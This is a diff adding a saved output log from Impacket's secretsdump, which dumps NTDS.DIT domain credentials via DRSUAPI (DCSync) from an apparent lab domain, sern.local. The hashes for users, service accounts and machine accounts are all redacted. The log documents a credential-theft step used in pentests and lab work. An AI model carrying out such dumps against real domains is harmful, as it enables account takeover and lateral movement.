@@ -1,0 +1,16 @@
+Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] Dumping Domain Credentials (domain\uid:rid:lmhash:nthash)
+[*] Using the DRSUAPI method to get NTDS.DIT secrets
+Administrator:500:<REDACTED_32HEX>:<REDACTED_32HEX>:::
+Guest:501:<REDACTED_32HEX>:<REDACTED_32HEX>:::
+krbtgt:502:<REDACTED_32HEX>:<REDACTED_32HEX>:::
+sern.local\kyoma:1103:<REDACTED_32HEX>:<REDACTED_32HEX>:::
+sern.local\nae:1104:<REDACTED_32HEX>:<REDACTED_32HEX>:::
+sern.local\moeka:1105:<REDACTED_32HEX>:<REDACTED_32HEX>:::
+sern.local\braun:1108:<REDACTED_32HEX>:<REDACTED_32HEX>:::
+sern.local\svc_backup:1109:<REDACTED_32HEX>:<REDACTED_32HEX>:::
+DC01$:1000:<REDACTED_32HEX>:<REDACTED_32HEX>:::
+FILESRV01$:1111:<REDACTED_32HEX>:<REDACTED_32HEX>:::
+MSGSRV01$:1112:<REDACTED_32HEX>:<REDACTED_32HEX>:::
+[*] Cleaning up... 
